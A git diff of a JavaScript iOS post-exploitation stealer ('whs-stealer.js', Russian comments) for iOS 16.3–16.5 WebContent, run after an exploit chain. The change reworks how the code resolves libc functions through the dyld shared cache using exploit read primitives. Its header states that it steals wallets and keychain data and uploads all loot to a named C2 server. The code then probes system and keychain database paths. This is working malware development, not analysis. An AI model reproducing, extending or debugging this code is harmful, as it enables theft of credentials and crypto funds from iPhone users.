@@ -1,5 +1,7 @@
 // JS, whs-stealer.js, iOS 16.3-16.5 WebContent (после Stage3):
-// Стылер кошельков + keychain через jd()-мост Coruna: caller.jd -> PLT-стабы bootstrap.dylib.
+// Стылер кошельков + keychain через jd()-мост Coruna: caller.jd -> функции libc из dyld shared cache.
+// Символы резолвим через их же ImageList (platformModule.cr().Sh().Jh(img).dlsym(name)),
+// т.к. PLT-слоты bootstrap.dylib не привязаны (в файле лежат не-релоцированные __stub_helper офсеты).
 // Весь лут уходит только на наш C2 (POST /upload). Требует: __whs_bsAddr, __whs_T.
 (function () {
     'use strict';
@@ -7,23 +9,10 @@
     var C2 = 'https://whs-gate-test-5si9.zai-ai.site';
     var MASK = 0x7FFFFFFFFFn; // 39-битная маска адреса (снимает PAC-биты)
 
-    // PLT-стабы bootstrap.dylib (__stubs @0xb280, шаг 12 байт: nop; ldr x16, [got]; br x16)
-    var STUB = {
-        getpid: 0xb4cc,
-        dlsym: 0xb4a8,
-        dlopen: 0xb49c,
-        dlclose: 0xb490,
-        malloc: 0xb4fc,
-        free: 0xb4c0,
-        memcpy: 0xb508,
-        memset_s: 0xb514,
-        err: 0xb454,       // ___error -> int* errno
-        strlen: 0xb604,
-        strncmp: 0xb61c,
-        exit: 0xb4b4
-    };
+    // картинки dyld shared cache, где ищем libc
+    var IMGS = ['libsystem_kernel.dylib', 'libsystem_c.dylib', 'libsystem_malloc.dylib', 'libsystem_platform.dylib', 'libdyld.dylib', 'libsystem_pthread.dylib'];
 
-    var P = null, J = null, I64 = null, BS = 0;
+    var P = null, J = null, I64 = null, PM = null, IL = null, BS = 0;
     var roots = [];   // GC-корни переданных в натив строк/буферов
     var syms = {};
 
@@ -47,11 +36,32 @@
         if (!pm) pm = mod('14669ca3b1519ba2a8f40be287f646d4d7593eb0');
         if (!um) um = mod('57620206d62079baad0e57e6d9ec93120c0f5247');
         if (!pm || !um) return false;
+        PM = pm;
         P = pm.platformState.exploitPrimitive;
         J = pm.platformState.caller;
         I64 = um.Int64;
         BS = globalThis.__whs_bsAddr;
         return !!(P && J && I64 && typeof BS === 'number' && BS > 0);
+    }
+
+    // ImageList по dyld shared cache (их же парсер)
+    function getIL() {
+        if (!IL) IL = PM.cr().Sh();
+        return IL;
+    }
+    function resolveSym(name) {
+        var il = getIL();
+        for (var i = 0; i < IMGS.length; i++) {
+            try {
+                var v = il.Jh(IMGS[i]).dlsym(name);
+                if (v) return BigInt(v);
+            } catch (e) {}
+        }
+        try {
+            var w = il.Kh(name);
+            if (w) return BigInt(w);
+        } catch (e) {}
+        return 0n;
     }
 
     function toI64(v) {
@@ -82,22 +92,21 @@
 
     function bsErrno() {
         try {
-            var ep = u64(jcall(BigInt(BS) + BigInt(STUB.err), [])) & MASK;
+            var ep = sym('__error');   // C-символ ___error
             if (ep === 0n) return -1;
-            return P.read32(ep);
+            var p = u64(jcall(ep, [])) & MASK;
+            if (p === 0n) return -1;
+            return P.read32(p);
         } catch (e) { return -1; }
     }
 
-    // dlsym(RTLD_DEFAULT, name) через стаб bootstrap
+    // символ из dyld shared cache (через их ImageList); имя без ведущего '_'
     function sym(name) {
         if (syms[name] !== undefined) return syms[name];
         var a = 0n;
-        try {
-            var r = jcall(BigInt(BS) + BigInt(STUB.dlsym), [0xFFFFFFFFFFFFFFFEn, cstr(name)]);
-            a = u64(r) & MASK;
-        } catch (e) { log('[STEAL] dlsym err ' + name + ': ' + e); }
+        try { a = resolveSym(name); } catch (e) { log('[STEAL] resolve err ' + name + ': ' + e); }
         syms[name] = a;
-        if (a === 0n) log('[STEAL] dlsym miss: ' + name);
+        if (a === 0n) log('[STEAL] resolve miss: ' + name);
         return a;
     }
 
@@ -327,38 +336,26 @@
             slog('s1-up-ok', 'bs=0x' + BS.toString(16) + ' T=' + (typeof globalThis.__whs_T === 'number' ? ('0x' + globalThis.__whs_T.toString(16)) : '?'));
             log('[STEAL] bridge OK bs=0x' + BS.toString(16) + ' T=' + (typeof globalThis.__whs_T === 'number' ? ('0x' + globalThis.__whs_T.toString(16)) : '?'));
 
-            // ── 0. СЕЙФ-ЗОНД: только чтение памяти, без вызова натива ───────────
+            // ── 1. Резолв libc через ImageList (их парсер dyld shared cache) ─────
+            slog('s2-resolving');
+            var openA = 0n, readA = 0n, closeA = 0n, lsA = 0n, opA = 0n, rdA = 0n, cdA = 0n, accA = 0n, mallA = 0n, freeA = 0n, cpyA = 0n, pidA = 0n, errA = 0n;
             try {
-                var _b0 = P.read32(BigInt(BS) + 0xb4ccn);
-                var _b1 = P.read32(BigInt(BS) + 0xb4d0n);
-                var _b2 = P.read32(BigInt(BS) + 0xb4d4n);
-                var _magic = P.read32(BigInt(BS));
-                var _tW = P.read32(BigInt(BS) + 0x15cf4n);
-                var _slotPid = P.read64(BigInt(BS) + 0x10188n);
-                var _slotMalloc = P.read64(BigInt(BS) + 0x101a8n);
-                var _slotDlsym = P.read64(BigInt(BS) + 0x10170n);
-                var _slotCfStr = P.read64(BigInt(BS) + 0x100e0n);
-                slog('s2-mem', 'stub=' + _b0.toString(16) + ',' + _b1.toString(16) + ',' + _b2.toString(16) +
-                    ' magic=' + _magic.toString(16) + ' tW=' + _tW.toString(16) +
-                    ' pid=0x' + _slotPid.toString(16) + ' malloc=0x' + _slotMalloc.toString(16) +
-                    ' dlsym=0x' + _slotDlsym.toString(16) + ' cfstr=0x' + _slotCfStr.toString(16));
-                slog('s2-mem-done');
-            } catch (e) { slog('s2-mem-err', String(e)); }
-            return;
+                openA = sym('open'); readA = sym('read'); closeA = sym('close'); lsA = sym('lseek');
+                opA = sym('opendir'); rdA = sym('readdir'); cdA = sym('closedir'); accA = sym('access');
+                mallA = sym('malloc'); freeA = sym('free'); cpyA = sym('memcpy'); pidA = sym('getpid'); errA = sym('__error');
+            } catch (e) { slog('s2-res-err', String(e)); }
+            slog('s2-res', 'open=0x' + openA.toString(16) + ' read=0x' + readA.toString(16) + ' close=0x' + closeA.toString(16) +
+                ' lseek=0x' + lsA.toString(16) + ' opendir=0x' + opA.toString(16) + ' readdir=0x' + rdA.toString(16) +
+                ' closedir=0x' + cdA.toString(16) + ' access=0x' + accA.toString(16) + ' malloc=0x' + mallA.toString(16) +
+                ' free=0x' + freeA.toString(16) + ' memcpy=0x' + cpyA.toString(16) + ' getpid=0x' + pidA.toString(16) + ' err=0x' + errA.toString(16));
+            if (openA === 0n || readA === 0n) { log('[STEAL] resolve fail — стоп'); return; }
 
-            // ── 1. Sanity: getpid через PLT-стаб bootstrap (0xb4cc) ─────────────
+            // ── 2. Sanity: вызов getpid через jd (функция из shared cache) ───────
             var pid = -999;
-            slog('s2-pre-getpid', '0x' + (BS + STUB.getpid).toString(16));
-            try { pid = s64(jcall(BigInt(BS) + BigInt(STUB.getpid), [])); } catch (e) { log('[STEAL] getpid err: ' + e); }
-            slog('s3-post-getpid', pid);
+            slog('s3-pre-getpid', '0x' + pidA.toString(16));
+            try { pid = s64(jcall(pidA, [])); } catch (e) { log('[STEAL] getpid err: ' + e); }
+            slog('s4-post-getpid', pid);
             log('[STEAL] getpid() = ' + pid);
-
-            // ── 2. dlsym-зонд ────────────────────────────────────────────────────
-            slog('s4-pre-sym');
-            var openA = sym('open');
-            slog('s5-sym-open', '0x' + openA.toString(16));
-            log('[STEAL] sym open=0x' + openA.toString(16) + ' read=0x' + sym('read').toString(16) + ' opendir=0x' + sym('opendir').toString(16));
-            if (openA === 0n) { log('[STEAL] no open() — стоп'); return; }
 
             // ── 3. Зонды файловой системы (что доступно WebContent) ─────────────
             var probes = ['/private/etc/passwd', '/etc/hosts', '/private/var/Keychains/keychain-2.db', '/var/Keychains/keychain-2.db',
